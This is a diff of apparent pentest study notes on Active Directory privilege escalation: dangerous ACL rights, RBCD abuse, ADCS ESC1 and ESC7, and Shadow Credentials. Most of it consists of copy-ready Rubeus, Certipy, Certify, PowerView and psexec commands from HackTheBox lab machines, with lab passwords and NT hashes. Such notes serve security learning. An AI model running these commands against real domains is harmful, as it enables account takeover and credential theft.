@@ -167,6 +167,142 @@ Miscellaneous Functions
 
 - The PAC contains authorization information (Username, SID, Group Memberships, Privileges). The PAC determines what a user can do after authentication.
 
+6. **Security Descriptor**
+
+- Every AD object contains a `Security Descriptor`. It consists of: owner, DACL (Permissions) and SACL (Auditing)
+```
++---------------------------+
+|      Security Descriptor  |
++---------------------------+
+| Owner                     |
+| DACL  (Permissions)       |
+| SACL   (Auditing)         |
++---------------------------+
+```
+
+The DACL determines: Who is allowed or denied access for example
+```
+John
+    |
+    +--> GenericWrite
+
+IT Admin
+    |
+    +--> GenericAll
+
+Helpdesk
+    |
+    +--> Reset Password
+```
+
+When we talk about ACL abuse, we are almost always talking about abusing entries in the DACL.
+
+Common Dangerous Rights You should recognize these immediately during BloodHound analysis.
+```
+GenericAll
+GenericWrite
+WriteDACL
+WriteOwner
+ForceChangePassword
+AllExtendedRights
+WriteProperty
+ReadLAPSPassword
+DS-Replication Rights
+```
+- **GenericAll** means: Full Control, Think of it as: chmod 777 for Active Directory objects.
+
+Why Is It Dangerous?: Because you can perform almost every operation allowed on that object.
+
+```
+John
+
+↓
+
+GenericAll
+
+↓
+
+Administrator
+```
+Possible actions include:
+```
+Reset password
+Add SPNs
+Shadow Credentials
+Modify group membership
+Modify ACLs
+Delete object
+Change attributes
+Add RBCD (computer objects)
+```
+
+- **WriteProperty**: Allows modification of Only SPNs (servicePrincipalName)
+
+```
+WriteProperty
+
+↓
+
+servicePrincipalName
+```
+
+- **WriteDACL**: Allows modification of the object's ACL. For example a user John can simply grant himself 'GenericAll' and then have full control.
+
+- **WriteOwner**: Allows changing the owner of an object. The owner of an object has an implicit ability to modify its DACL.
+```
+WriteOwner
+
+↓
+
+Become Owner
+
+↓
+
+WriteDACL
+
+↓
+
+GenericAll
+```
+This is why WriteOwner often leads to full compromise of that object. Think of it as a chain, not a single permission.
+
+- **ForceChangePassword**: Allows resetting another user's password without knowing the current password.
+
+The attacker immediately gains access to the account. However: The user notices. Existing sessions may be disrupted abd Password-related alerts may fire. Compared to Shadow Credentials, it's much noisier.
+
+
+- **AllExtendedRights**: Allows execution of special AD operations. Depending on the target object, AllExtendedRights can be highly valuable.
+
+Example operrations
+```
+Reset Password
+
+Replication
+
+Certificate Enrollment
+```
+
+- **DS-Replication Rights**
+
+If you see:
+```
+Replicating Directory Changes
+
+Replicating Directory Changes All
+
+Replicating Directory Changes In Filtered Set
+```
+immediately think:
+```
+DCSync
+```
+These rights allow an account to request password data from the Domain Controller, similar to how a DC replicates to another DC.
+
+
+
+
+
+
 
 # KEY CONCEPTS
 
@@ -277,6 +413,55 @@ Now if Attacker has GenericAll over SQL01$ The attacker can modify: msDS-Allowed
 | Most Dangerous?    | ✅ Yes         | Moderate          | Moderate            |
 | Common Abuse?      | TGT Theft     | S4U Abuse         | ACL Abuse           |
 
+
+**Active Directory Certificate Services (ADCS)**
+
+Active Directory Certificate Services (ADCS) is Microsoft's Public Key Infrastructure (PKI) solution.
+
+It allows an organization to issue digital certificates for:
+
+- User authentication
+- Computer authentication
+- Smart card logon
+- WiFi authentication
+- VPN authentication
+- Web servers (HTTPS)
+- Code signing
+- Email encryption
+
+Instead of proving identity using only passwords, ADCS allows proving identity using certificates. The certificate acts as an identity token.
+
+****************Main Components of ADCS********************
+
+- `Certificate Authority (CA)`: The server that issues certificates
+
+- `Certificate Templates`: Templates define Who can request certificates, What certificates can be used for, Expiration period, Subject name rules and Approval requirements
+```
+for example
+
+User Template
+Machine Template
+WebServer Template
+VPN Template
+```
+Templates are where most attacks happen.
+
+- `Enterprise CA`: Integrated with Active Directory. Can automatically issue certificates to domain users. Most ADCS abuses target Enterprise CAs
+
+
+>Why Attackers Love ADCS?? - Passwords can change and expired but certificates are long-lived, often ignored and hardly monitored. A certificate may remain valid for 1 or 3 or 5 years or more.
+
+
+Common ADCS Attack Categories
+
+The industry commonly uses ESC (Escalation Scenarios) Originally documented by SpecterOps.
+```
+ESC1
+ESC2
+ESC3
+...
+ESC16
+```
 
 
 
@@ -721,11 +906,595 @@ FAKEPC$
             v
 6. Access FILESERVER$
    as Administrator
+```
+
+**ATTACK**
+
+To exploit this type of delegation, an attacker must gain access to an account with Write permissions on the targeted resource (computer object), such as GenericAll, GenericWrite, and WriteDACL. This access is necessary to modify the Resource-Based Constrained Delegation (RBCD) settings on the targeted resource.
+
+- Attack Requirements
+  - Obtain access to an account with Write permissions to modify a computer object’s msDS-AllowedToActOnBehalfOfOtherIdentity attribute, granting permissions to the compromised account.
+  - Control an object with a Service Principal Name (SPN). This could involve using an existing computer where we hold administrator privileges or creating a fake computer object if necessary.
+
+1. The attacker gains access to a domain user account that can add computers to the domain. By default, domain users are part of the Authenticated Users group, allowing them to add up to 10 computers to the domain. 
+
+2. The compromised user must have Write privileges over the targeted computer. Required permissions include GenericAll, GenericWrite, or WriteDACL.
+
+**Exploit using PowerView.ps1 (dev version) and Powermad**
+
+Powerview - https://github.com/PowerShellMafia/PowerSploit/blob/master/Recon/PowerView.ps1
+Powermad - https://github.com/Kevin-Robertson/Powermad/blob/master/Powermad.ps1
+
+- We download PowerMad and PowerView (dev version) scripts from GitHub, upload them to the compromised machine through Evil-WinRM or any other tools, then import them using the PowerShell Import-module command to allow us to use them.
+
+```
+##Upload Files through Evil-WinRM 
+
+upload /path-to-the-file/PowerView.ps1
+
+#Import PowerShell Modules
+import-module .\Powermad.ps1
+import-module .\PowerView.ps1
+```
+
+- Next, we check the value of the ms-ds-machineaccountquota attribute with the Active Directory Get-ADDomain command to see if our domain user can add machines to the domain.
+
+```
+#Get the machine quota
+Get-ADDomain | Select-Object -ExpandProperty DistinguishedName | Get-ADObject -Properties 'ms-DS-MachineAccountQuota'
+```
+
+![alt text](image-4.png)
+
+- Also, we check the msds-allowedtoactonbehalfofotheridentity attribute with the PowerViewGet-DomainComputer command to see how many services are listed on the computer. the list would be empty, but generally, we can add a new value to the attribute even if the value is not empty.
+
+![alt text](image-3.png)
+
+- Next, we create a new fake computer object with PowerMad, then verify that it is added correctly to the domain by running the Get-DomainComputer command.
+```
+#PowerMad 
+New-MachineAccount -MachineAccount FakeComputer -Password $(ConvertTo-SecureString 'Password123456' -AsPlainText -Force) -Verbose
+
+#PowerView (dev)
+Get-DomainComputer FakeComputer
+```
+![alt text](image-2.png)
+![alt text](image-1.png)
+
+- Then, we set the security descriptor for ourFakeComputer principal and add it to the msds-allowedtoactonbehalfofotheridentity attribute value of the DC computer object.
+```
+#Change the SID in this command with the SID from your created fake machine
+$SD = New-Object Security.AccessControl.RawSecurityDescriptor -ArgumentList "O:BAD:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;S-1-5-21-2552734371-813931464-1050690807-1154)"
+
+$SDBytes = New-Object byte[] ($SD.BinaryLength)
+
+$SD.GetBinaryForm($SDBytes, 0)
+
+#Replace the DC machien with any target machhine
+Get-DomainComputer DC | Set-DomainObject -Set @{'msds-allowedtoactonbehalfofotheridentity'=$SDBytes} -Verbose
+```
+![alt text](image-5.png)
+
+![alt text](image-6.png)
+
+- Now, we assign the delegation privilege to add our FakeComputer to the DC machine trusted list and verify if everything works as excepted by running the Get-DomainComputer command in PowerView and filtering for the delegation attribute.
+
+```
+#PoweView(dev)
+
+#Replace the DC machine with any target machine
+Get-DomainComputer DC -Properties ‘msds-allowedtoactonbehalfofotheridentity’
+```
+![alt text](image-7.png)
+
+- Next, we use Rubeus to generate an RC4 hash of the password we set for the FakeComputer, then use the hash to request a service ticket using the S4U Kerberos extension. This step will allow us to request a service ticket for any user on the domain, which we will utilize to request a user with an elevated privilege, such as a domain admin.
+
+Note: Upload Rubeus to the compromised machine.
+```
+#Generat RC4 hash for the FakeComputer account with the same password 
+#the object was created with
+
+.\Rubeus.exe hash /password:Password123456 /user:FakeComputer$ /domain:support.htb
+
+#Requesting service ticket to impersonate the administator
+.\Rubeus.exe s4u /user:FakeComputer$ /rc4:FFCE0C45C18CFDBB3EC16289A9D704DA /impersonateuser:administrator /msdsspn:cifs/dc.support.htb /domain:support.htb /ptt
+
+#Requesting service ticket to impersonate the administator (without white space) - use this command instead
+.\Rubeus.exe s4u /user:FakeComputer$ /rc4:FFCE0C45C18CFDBB3EC16289A9D704DA /impersonateuser:administrator /msdsspn:cifs/dc.support.htb /domain:support.htb /ptt /nowrap
+```
+![alt text](image-8.png)
+
+Note - So, when requesting an S4U ticket with Rubeus, specify your computer name with the $ sign. Failing to include the $ sign, Rubeus won’t find the computer object in Active Directory domain, and the request will fail.
+
+![alt text](image-9.png)
+
+- At this point, we should be able to view our ticket by running the command klist, as seen below. Theoretically, this ticket should give us access to the DC machine (dc.support.htb) as an administrator. However, attempting to list the C$ directory on the DC failed as the request was denied.
+
+![alt text](image-10.png)
+
+![alt text](image-11.png)
+
+- So instead we copy the Base64 generated ticket locally, remove the whitespace from the value with this online tool, and create a new file called a ticket. kirbi.bs64
+
+online tool - https://www.browserling.com/tools/remove-all-whitespace
+
+Note: we can also remove the space by including /nowrap parameter in the Rubeus command.
+
+- Next, we create a new file called a “ticket.kirbi” with the Base64 decoded value of the previous ticket.
+
+```
+base64 -d ticket.kirbi.bs64 > ticket.kirbi
+```
+- Then, we convert this ticket with TicketConverter.py script from a kirbi format, a binary format, to ccache, a text-based format, to enable us to store the Kerberos ticket locally and use it later.
+```
+#Convert the kirbi ticket to 
+#TicketConvert.py - Impacket Tool
+
+python3-impacket/examples/ticketConverter.py ticket.kirbi ticket.ccache
+```
+![alt text](image-13.png)
+- Now, we use our converted ticket to access the DC machine by setting the KRB5CCNAME environment variable to our stored ticket (ticket.ccache) and using the psexec script from Impacket tools to grant us a remote code execution.
+```
+KRB5CCNAME=ticket.ccache psexec.py support.htb/administrator@dc.support.htb -k -no-pass
+```
+![alt text](image-12.png)
+
+**Common error**
+
+- if clock is skewed on your machine you might get error, Kerberos is specific on timing. we can fix it by below command.
+```
+#The IP address is for the domain-controller machine
+sudo ntpdate 10.10.11.174
+```
+
+# ADCS
+
+Common ADCS Attack Categories
+
+The industry commonly uses ESC (Escalation Scenarios) Originally documented by SpecterOps.
+```
+ESC1
+ESC2
+ESC3
+...
+ESC16
+```
+
+**ESC1**
+
+Misconfigured Template, with below conditions
+```
+ENROLLEE_SUPPLIES_SUBJECT = Enabled
+
+AND
+
+Client Authentication EKU
+
+AND
+
+Domain Users can enroll
+```
+
+Attack -> Attacker requests a certificate, But specifies: Administrator as the subject. The CA trusts the request and Certificate is issued.
+```
+Attacker
+   |
+Request certificate
+for Administrator
+   |
+   v
+CA
+   |
+Issues certificate
+   |
+   v
+Administrator Authentication
+```
+
+**ESC2**
+
+Template allows arbitrary purposes,  Improper EKUs and can sometimes be transformed into authentication certificates.
+
+**ECS3**
+
+This is Enrollment Agent abuse., Allows requesting certificates on behalf of other users.
+
+```
+Enrollment Agent
+      |
+      v
+Request certificate
+for Administrator
+      |
+      v
+Administrator Certificate
+```
+
+**ESC4**
+
+This is a Template ACL abuse. In this attacker can modify certificate template. For example atacker has permisions such as WriteOwner, WriteDACL, GenericALl, this he can modify template settings to become vulnerable to ESC1 and then exploit it.
+
+
+**ESC6**
+
+In this scenario CA allows SAN specification. So a user can specify UPN=Administrator during enrollment and CA incorrectly trusts it.
+
+**ESC8**
+
+In this scenario we can use NTLM relay ADCS web enrollment and get user certificate. this is dangeroous as If a user's certificate is obtained, The attacker becomes that user. and If a machine certificate is obtained, The attacker becomes that machine account.
+
+```
+Normal Flow
+
+User
+  |
+  | Authenticates
+  v
+AD CS Web Enrollment
+  |
+  v
+Certificate Issued
+```
+
+```
+ESC8 attack flow
+
+Victim
+   |
+NTLM Authentication
+   |
+Relay
+   |
+ADCS Web Enrollment
+   |
+Certificate Issued
+```
+Many organizations expose: "http://server/certsrv/", This is the AD CS Web Enrollment portal. If it accepts NTLM authentication, an attacker can relay a victim's NTLM authentication there and request a certificate. The CA sees: Authenticated User = Victim and issues a certificate.
+
+1. The attacker forces a machine or user to authenticate. this can be through any way like LLMNR poisoning, WebDav tricks, Printer bug etc.
+2. The attacker relays that auhentication to http://server/certsrv/ or other certificate enrollment endpoiint.
+3. The attacker then submits a certificate requests depending on avilable templates, The CA thinks the victim submitted the request and issues certificate pfx file.
+
+
+### Abuse (AD CS)
+Active Directory Certificate Services (AD CS) is Microsoft’s Public Key Infrastructure (PKI) implementation that enables the issuance, management, and revocation of digital certificates. 
+These certificates, in the X.509 format, are used for various purposes such as encryption, digital signatures, and user authentication within an Active Directory environment.
+
+By exploiting misconfigurations and vulnerabilities in AD CS, attackers can abuse certificates to authenticate as any user or machine, granting them extensive privileges and compromising the entire domain. One of the most significant risks associated with AD CS is domain escalation.
+
+[More](https://redfoxsec.com/blog/exploiting-active-directory-certificate-services-ad-cs/)
+
+We can do this using below tools
+
+
+1. Certipy - remotely from kali
+
+2. Certify - by uploading it on target
+
+**Certipy**
+
+It has a `find` command that will identify the vulnerable template: [Certipy] (https://github.com/ly4k/Certipy)
+```
+1. Identify vulnerable template using 'find' command 
+2. get the `.pfx` file using command `req` as we did using certify.exe and openssl 
+3. using `auth` command take that certificate (administrator.pfx) and get the hash.
+```
+
+1. Identify vulnerable template using command `find`
+```
+certipy-ad find -u ryan.cooper -p NuclearMosquito3 -target 10.10.11.202 -text -stdout -vulnerable
+```
+2. get the `.pfx` file using command `req` as we did using certify.exe and openssl 
+```
+certipy-ad req -u ryan.cooper -p NuclearMosquito3 -target 10.10.11.202 -upn administrator@sequel.htb -ca sequel-dc-ca -template UserAuthentication
+```
+3. using `auth` command take that certificate (administrator.pfx) and get the hash.
+```
+certipy auth -pfx administrator.pfx
+```
+
+**Attack Scenario 1 ESC7**
+
+[More] (https://0xdf.gitlab.io/2024/03/16/htb-manager.html#enumeration)
+
+0. Find vulernale tempplate
+```
+certipy find -dc-ip 10.10.11.236 -ns 10.10.11.236 -u raven@manager.htb -p 'R4v3nBe5tD3veloP3r!123' -vulnerable -stdout
+```
+We found Raven has dangerous permissions, with the label ESC7.
+
+ESC7 is when a user has either the “Manage CA” or “Manage Certificates” access rights on the certificate authority itself. Raven has ManageCa rights (shown in the output above).
+
+The steps to exploit this are on the Certipy README. https://github.com/ly4k/Certipy
+
+1. First, I’ll need to use the Manage CA permission to give Raven the Manage Certificates permission:
+```
+certipy ca -ca manager-DC01-CA -add-officer raven -username raven@manager.htb -p 'R4v3nBe5tD3veloP3r!123'
+```
+2. Now Raven shows up there where they didn’t before:
+```
+certipy find -dc-ip 10.10.11.236 -ns 10.10.11.236 -u raven@manager.htb -p 'R4v3nBe5tD3veloP3r!123' -vulnerable -stdout
+...[snip]...
+        ManageCertificates              : MANAGER.HTB\Administrators
+                                          MANAGER.HTB\Domain Admins
+                                          MANAGER.HTB\Enterprise Admins
+                                          MANAGER.HTB\Raven
+...[snip]...
+```
+3. The first step is to request a certificate based on the Subordinate Certification Authority (SubCA) template provided by ADCS.
+```
+certipy req -ca manager-DC01-CA -target dc01.manager.htb -template SubCA -upn administrator@manager.htb -username raven@manager.htb -p 'R4v3nBe5tD3veloP3r!123'
+```
+4. This fails, but it saves the private key involved. Then, using the Manage CA and Manage Certificates privileges, I’ll use the ca subcommand to issue the request:
+```
+certipy ca -ca manager-DC01-CA -issue-request 13 -username raven@manager.htb -p 'R4v3nBe5tD3veloP3r!123'
+```
+5. Now, the issued certificate can be retrieved using the req command:
+```
+certipy req -ca manager-DC01-CA -target dc01.manager.htb -retrieve 13 -username raven@manager.htb -p 'R4v3nBe5tD3veloP3r!123'
+```
+6. With this certificate as the administrator user, the easiest way to get a shell is to use it to get the NTLM hash for the user with the auth command
+```
+certipy auth -pfx administrator.pfx -dc-ip manager.htb
+```
+7. I’ll use ntpdate to sync my VM’s time to Manager’s:
+```
+sudo ntpdate 10.10.11.236
+```
+8. Now it works, leaking the hash:
+```
+oxdf@hacky$ certipy auth -pfx administrator.pfx -dc-ip 10.10.11.236                                   
+Certipy v4.8.2 - by Oliver Lyak (ly4k)
+
+[*] Using principal: administrator@manager.htb
+[*] Trying to get TGT...
+[*] Got TGT
+[*] Saved credential cache to 'administrator.ccache'
+[*] Trying to retrieve NT hash for 'administrator'
+[*] Got hash for 'administrator@manager.htb': aad3b435b51404eeaad3b435b51404ee:ae5064c2f62317332c88629e025924ef
+```
+With the hash, I can get a shell as administrator using Evil-WinRM:
+
+**Attack Scenario 1 ESC9**
+
+[More](https://0xdf.gitlab.io/2025/03/15/htb-certified.html#esc9-background)
+
+
+**Certify**
+```
+0. Identify is cetificate issuer is AD 
+1. Identify ADCS 
+2. Identify Vulnerable Template
+3. Abuse Template
+4. Check for scenario in Certify Github Readme and exploit and get the NTLM hash
+```
+0. Identify is cetificate issuer is AD 
+
+```
+# It’s interesting to note the certificate authority that issued the certificate is sequel-DC-CA.
+
+
+oxdf@hacky$ openssl s_client -showcerts -connect 10.10.11.202:3269  | openssl x509 -noout -text
+...[snip]...                                                
+Certificate:                                                     
+    Data:                                                        
+        Version: 3 (0x2)                                         
+        Serial Number:   
+            1e:00:00:00:04:90:52:7b:fc:91:38:74:2f:00:00:00:00:00:04 
+        Signature Algorithm: sha256WithRSAEncryption
+        Issuer: DC = htb, DC = sequel, CN = sequel-DC-CA
+        Validity                                  
+            Not Before: Nov 18 21:20:35 2022 GMT
+            Not After : Nov 18 21:20:35 2023 GMT
+        Subject: CN = dc.sequel.htb   
+        Subject Public Key Info:                   
+            Public Key Algorithm: rsaEncryption
+...[snip]...
+```
+
+1. Identify ADCS 
+
+Another quick way to check for this is using crackmapexec
+```
+# It finds the same CN: sequel-DC-CA that I noticed above.
+
+oxdf@hacky$ crackmapexec ldap 10.10.11.202 -u ryan.cooper -p NuclearMosquito3 -M adcs
+SMB         10.10.11.202    445    DC               [*] Windows 10.0 Build 17763 x64 (name:DC) (domain:sequel.htb) (signing:True) (SMBv1:False)
+LDAPS       10.10.11.202    636    DC               [+] sequel.htb\ryan.cooper:NuclearMosquito3 
+ADCS                                                Found PKI Enrollment Server: dc.sequel.htb
+ADCS                                                Found CN: sequel-DC-CA
+```
+
+2. Identify Vulnerable Template
+
+For this we will use a tool called `Certify` (Certify is a C# tool to enumerate and abuse misconfigurations in Active Directory Certificate Services (AD CS).)
+
+Download Certify from SharpCollection [here](https://github.com/Flangvik/SharpCollection/tree/master/NetFramework_4.7_Any) and upload it to target.
+```
+*Evil-WinRM* PS C:\tmp> upload certify.exe
+```
+As per Certify [ReadMe](https://github.com/GhostPack/Certify) 
+
+By default, this looks across standard low privilege groups. I like to add /currentuser to instead look across the groups for the current user, but both are valuable depending on the scenario.
+```
+*Evil-WinRM* PS C:\tmp> .\Certify.exe find /vulnerable /currentuser
+```
+This gives us vulnerable certificate.
+```
+[!] Vulnerable Certificates Templates :
+
+    CA Name                               : dc.sequel.htb\sequel-DC-CA
+    Template Name                         : UserAuthentication
+    Schema Version                        : 2
+    Validity Period                       : 10 years
+    Renewal Period                        : 6 weeks
+    msPKI-Certificate-Name-Flag          : ENROLLEE_SUPPLIES_SUBJECT
+    mspki-enrollment-flag                 : INCLUDE_SYMMETRIC_ALGORITHMS, PUBLISH_TO_DS
+    Authorized Signatures Required        : 0
+    pkiextendedkeyusage                   : Client Authentication, Encrypting File System, Secure Email
+    mspki-certificate-application-policy  : Client Authentication, Encrypting File System, Secure Email
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights           : sequel\Domain Admins          S-1-5-21-4078382237-1492182817-2568127209-512
+                                      sequel\Domain Users           S-1-5-21-4078382237-1492182817-2568127209-513
+                                      sequel\Enterprise Admins      S-1-5-21-4078382237-1492182817-2568127209-519
+      Object Control Permissions
+        Owner                       : sequel\Administrator          S-1-5-21-4078382237-1492182817-2568127209-500
+        WriteOwner Principals       : sequel\Administrator          S-1-5-21-4078382237-1492182817-2568127209-500
+                                      sequel\Domain Admins          S-1-5-21-4078382237-1492182817-2568127209-512
+                                      sequel\Enterprise Admins      S-1-5-21-4078382237-1492182817-2568127209-519
+        WriteDacl Principals        : sequel\Administrator          S-1-5-21-4078382237-1492182817-2568127209-500
+                                      sequel\Domain Admins          S-1-5-21-4078382237-1492182817-2568127209-512
+                                      sequel\Enterprise Admins      S-1-5-21-4078382237-1492182817-2568127209-519
+        WriteProperty Principals    : sequel\Administrator          S-1-5-21-4078382237-1492182817-2568127209-500
+                                      sequel\Domain Admins          S-1-5-21-4078382237-1492182817-2568127209-512
+                                      sequel\Enterprise Admins      S-1-5-21-4078382237-1492182817-2568127209-519
+
+
+
+Certify completed in 00:00:10.6704482
 
 ```
 
+3. Abuse Template
 
-# PERSISTENCE
+we can have multiple scenerio as per Certify [ReadMe](https://github.com/GhostPack/Certify) 
+
+In above case The danger is that sequel\Domain Users has Enrollment Rights for the certificate (this is scenario 3 in the Certify README).
+
+1. Request a certificate with an alternative name of administrator. It returns a cert.pem
+```
+*Evil-WinRM* PS C:\tmp> .\Certify.exe request /ca:dc.sequel.htb\sequel-DC-CA /template:UserAuthentication /altname:administrator
+```
+
+2. Copy everything from -----BEGIN RSA PRIVATE KEY----- to -----END CERTIFICATE----- into a file cert.pem on our host and convert it to a .pfx using the command given, entering no password when prompted:
+```
+openssl pkcs12 -in cert.pem -keyex -CSP "Microsoft Enhanced Cryptographic Provider v1.0" -export -out cert.pfx
+```
+
+3. Upload cert.pfx, as well as a copy of Rubeus downloaded from [SharpCollection](https://github.com/GhostPack/Rubeus) [download](https://github.com/r3motecontrol/Ghostpack-CompiledBinaries/blob/master/Rubeus.exe), and then run the asktgt command, passing it the certificate to get a TGT as administrator
+
+```
+*Evil-WinRM* PS C:\tmp> upload cert.pfx
+*Evil-WinRM* PS C:\tmp> upload Rubeus.exe
+```
+```
+*Evil-WinRM* PS C:\tmp> .\Rubeus.exe asktgt /user:administrator /certificate:C:\tmp\cert.pfx /getcredentials /show /nowrap
+```
+
+4. We got the NTLM hash in last, now we can simply winrm using this
+
+```
+evil-winrm -i 10.10.11.202 -u administrator -H A52F78E4C751E5F5E17E1E9F3E58F4EE
+```
+
+
+# Shadoow Credentials (msDS-KeyCredentialLink)
+
+Why Is It Called "Shadow" Credentials? - becuase The victim never sees: password change, modied, instead The attacker simply adds a hidden authentication method. It's essentially a secret backdoor login.
+
+Normally attack paths with ACL GenericWrite, GenericAll, WriteProperty and WriteDACL go for ForceChangePassword, but in shadow credential you simply add another authentication and this is more stealthy.
+
+Instead of stealing a password or hash, the attacker `adds their own authentication key` to an AD account and then authenticates as that account using a certificate.
+
+The attack abuses the Active Directory attribute: `msDS-KeyCredentialLink`, The msDS-KeyCredentialLink feature allows to link an X509 certificate to a domain object, that's all.
+
+The attacker adds their own key to the victim account, Now AD believes the attacker's certificate belongs to the victim.
+
+Note - People usually focus only on Administrator user account, but computer accounts are also valuable, for example DC01$, if you modify msDS-KeyCredentialLink of it you can authenticate as the Domain Controller machine account. this can further lead to DCSync and Domain compromise.
+
+```
+ACL Control
+      |
+      v
+Modify msDS-KeyCredentialLink
+      |
+      v
+Add Attacker Key
+      |
+      v
+PKINIT Authentication
+      |
+      v
+Become Target User
+```
+
+**Attack requirements**
+
+- Attacker needs to be in a domain that supports PKINIT and containing at least one Domain Controller running Windows Server 2016 or above.
+- Have control over an account that can edit the target object's msDs-KeyCredentialLink attribute.
+
+1. Once attacker identify he has permission to modify attribute on target (ieGenericWrite or GenericAll), attacker adds their own public key to the msDS-KeyCredentialLink attribute of the target account. This process essentially “registers” the attacker’s key as a valid authentication method for the target. 
+
+2. The attacker then creates a X509 certificate in PFX format using the private key associated with the injected public key.
+3. With the generated certificate, the attacker authenticates to the domain using PKINIT. The KDC validates the attacker’s public key against the msDS-KeyCredentialLink attribute and issues a Ticket Granting Ticket (TGT) for the target account.
+4. Now Attacker got TGT for the target, using this attacker can Extract NTLM hashes from the Privilege Attribute Certificate (PAC).
+
+We can do this using `Certipy` with just one command.
+
+```
+certipy shadow auto -username judith.mader@certified.htb -password judith09 -account management_svc -target certified.htb -dc-ip 10.10.11.41
+```
+Example - where it gives ntlm hash
+```
+oxdf@hacky$ certipy shadow auto -username judith.mader@certified.htb -password judith09 -account management_svc -target certified.htb -dc-ip 10.10.11.41
+Certipy v4.8.2 - by Oliver Lyak (ly4k)
+
+[*] Targeting user 'management_svc'
+[*] Generating certificate
+[*] Certificate generated
+[*] Generating Key Credential
+[*] Key Credential generated with DeviceID '91c77677-13a9-3225-4533-8a5ec50d7c90'
+[*] Adding Key Credential with device ID '91c77677-13a9-3225-4533-8a5ec50d7c90' to the Key Credentials for 'management_svc'
+[*] Successfully added Key Credential with device ID '91c77677-13a9-3225-4533-8a5ec50d7c90' to the Key Credentials for 'management_svc'
+[*] Authenticating as 'management_svc' with the certificate
+[*] Using principal: management_svc@certified.htb
+[*] Trying to get TGT...
+[*] Got TGT
+[*] Saved credential cache to 'management_svc.ccache'
+[*] Trying to retrieve NT hash for 'management_svc'
+[*] Restoring the old Key Credentials for 'management_svc'
+[*] Successfully restored the old Key Credentials for 'management_svc'
+[*] NT hash for 'management_svc': a091c1832bcdd4677c28b5a6a1295584
+```
+
+
+# ACL Abuse
+
+BloodHound Mental Model: When you see a permission, don't stop there. Ask: What attack does this permission enable?
+
+
+
+| Permission            | First Question                             |
+| --------------------- | ------------------------------------------ |
+| GenericAll            | "Can I fully control this object?"         |
+| GenericWrite          | "Which attributes can I modify?"           |
+| WriteProperty         | "Which specific attribute is writable?"    |
+| WriteDACL             | "Can I grant myself more rights?"          |
+| WriteOwner            | "Can I become owner, then change the ACL?" |
+| ForceChangePassword   | "Can I take over this account?"            |
+| DS-Replication Rights | "Can I perform DCSync?"                    |
+
+
+This is one of the most useful tables to memorize:
+
+| Permission                        | Typical Abuse                               |
+| --------------------------------- | ------------------------------------------- |
+| GenericAll (User)                 | Reset Password, Shadow Credentials, Add SPN |
+| GenericAll (Computer)             | RBCD, Shadow Credentials                    |
+| GenericWrite (User)               | Shadow Credentials, Targeted Kerberoasting  |
+| GenericWrite (Computer)           | RBCD, Shadow Credentials                    |
+| WriteProperty (SPN)               | Targeted Kerberoasting                      |
+| WriteProperty (KeyCredentialLink) | Shadow Credentials                          |
+| WriteDACL                         | Grant GenericAll                            |
+| WriteOwner                        | Become Owner → WriteDACL → GenericAll       |
+| ForceChangePassword               | Account Takeover                            |
+| Replication Rights                | DCSync                                      |
+
+
+
+
+# TICKET FORGERY (PERSISTENCE)
 
 #### Golden Ticket (Forged TGT)
 
@@ -4188,237 +4957,6 @@ nt authority\system
 
 
 
-### Abuse (AD CS) Active Directory Certificate Services
-Active Directory Certificate Services (AD CS) is Microsoft’s Public Key Infrastructure (PKI) implementation that enables the issuance, management, and revocation of digital certificates. 
-These certificates, in the X.509 format, are used for various purposes such as encryption, digital signatures, and user authentication within an Active Directory environment.
-
-By exploiting misconfigurations and vulnerabilities in AD CS, attackers can abuse certificates to authenticate as any user or machine, granting them extensive privileges and compromising the entire domain. One of the most significant risks associated with AD CS is domain escalation.
-
-[More](https://redfoxsec.com/blog/exploiting-active-directory-certificate-services-ad-cs/)
-
-We can do this using below tools
-
-
-1. Certipy - remotely from kali
-
-2. Certify - by uploading it on target
-
-**Certipy**
-
-It has a `find` command that will identify the vulnerable template: [Certipy] (https://github.com/ly4k/Certipy)
-```
-1. Identify vulnerable template using 'find' command 
-2. get the `.pfx` file using command `req` as we did using certify.exe and openssl 
-3. using `auth` command take that certificate (administrator.pfx) and get the hash.
-```
-
-1. Identify vulnerable template using command `find`
-```
-certipy-ad find -u ryan.cooper -p NuclearMosquito3 -target 10.10.11.202 -text -stdout -vulnerable
-```
-2. get the `.pfx` file using command `req` as we did using certify.exe and openssl 
-```
-certipy-ad req -u ryan.cooper -p NuclearMosquito3 -target 10.10.11.202 -upn administrator@sequel.htb -ca sequel-dc-ca -template UserAuthentication
-```
-3. using `auth` command take that certificate (administrator.pfx) and get the hash.
-```
-certipy auth -pfx administrator.pfx
-```
-
-**Attack Scenario 1 ESC7**
-
-[More] (https://0xdf.gitlab.io/2024/03/16/htb-manager.html#enumeration)
-
-0. Find vulernale tempplate
-```
-certipy find -dc-ip 10.10.11.236 -ns 10.10.11.236 -u raven@manager.htb -p 'R4v3nBe5tD3veloP3r!123' -vulnerable -stdout
-```
-We found Raven has dangerous permissions, with the label ESC7.
-
-ESC7 is when a user has either the “Manage CA” or “Manage Certificates” access rights on the certificate authority itself. Raven has ManageCa rights (shown in the output above).
-
-The steps to exploit this are on the Certipy README. https://github.com/ly4k/Certipy
-
-1. First, I’ll need to use the Manage CA permission to give Raven the Manage Certificates permission:
-```
-certipy ca -ca manager-DC01-CA -add-officer raven -username raven@manager.htb -p 'R4v3nBe5tD3veloP3r!123'
-```
-2. Now Raven shows up there where they didn’t before:
-```
-certipy find -dc-ip 10.10.11.236 -ns 10.10.11.236 -u raven@manager.htb -p 'R4v3nBe5tD3veloP3r!123' -vulnerable -stdout
-...[snip]...
-        ManageCertificates              : MANAGER.HTB\Administrators
-                                          MANAGER.HTB\Domain Admins
-                                          MANAGER.HTB\Enterprise Admins
-                                          MANAGER.HTB\Raven
-...[snip]...
-```
-3. The first step is to request a certificate based on the Subordinate Certification Authority (SubCA) template provided by ADCS.
-```
-certipy req -ca manager-DC01-CA -target dc01.manager.htb -template SubCA -upn administrator@manager.htb -username raven@manager.htb -p 'R4v3nBe5tD3veloP3r!123'
-```
-4. This fails, but it saves the private key involved. Then, using the Manage CA and Manage Certificates privileges, I’ll use the ca subcommand to issue the request:
-```
-certipy ca -ca manager-DC01-CA -issue-request 13 -username raven@manager.htb -p 'R4v3nBe5tD3veloP3r!123'
-```
-5. Now, the issued certificate can be retrieved using the req command:
-```
-certipy req -ca manager-DC01-CA -target dc01.manager.htb -retrieve 13 -username raven@manager.htb -p 'R4v3nBe5tD3veloP3r!123'
-```
